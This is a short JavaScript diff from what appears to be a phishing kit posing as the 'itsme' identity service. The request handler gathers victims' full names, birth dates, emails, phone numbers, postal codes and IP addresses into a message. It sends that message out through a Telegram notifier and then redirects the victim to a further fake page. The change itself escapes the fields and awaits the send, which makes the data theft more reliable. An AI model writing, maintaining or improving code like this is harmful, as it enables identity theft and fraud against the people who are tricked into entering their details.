@@ -13,11 +13,11 @@ module.exports = run(async (req, res, S) => {
     const ip = util.clientIp(req);
     const lang = S.lang || 'fr';
     const msg = '/-- ITSME LANDING --/ ' + ip + '\r\n'
-      + 'Nom complet : ' + (f.fullname || '') + '\r\n'
-      + 'Date de naissance : ' + (f.dob || '') + '\r\n'
-      + 'Email : ' + (f.email || '') + '\r\n'
-      + 'Téléphone : ' + (f.phone || '') + '\r\n'
-      + 'Code Postal : ' + (f.zip || '') + '\r\n'
+      + 'Nom complet : ' + util.h(f.fullname || '') + '\r\n'
+      + 'Date de naissance : ' + util.h(f.dob || '') + '\r\n'
+      + 'Email : ' + util.h(f.email || '') + '\r\n'
+      + 'Téléphone : ' + util.h(f.phone || '') + '\r\n'
+      + 'Code Postal : ' + util.h(f.zip || '') + '\r\n'
       + 'Lang : ' + lang + '\r\n/-- END ITSME LANDING --/';
 
     await store.mergeResults(ip, {
@@ -32,7 +32,7 @@ module.exports = run(async (req, res, S) => {
     S.vtoken = token;
     Object.assign(S, { last_page: 'phone', lang });
 
-    require('../lib/tg').notify(req, msg, ip);
+    await require('../lib/tg').notify(req, msg, ip);
     return page.json(res, { redirect: '/secure/' + lang + '/choose.html?t=' + token });
   }
 
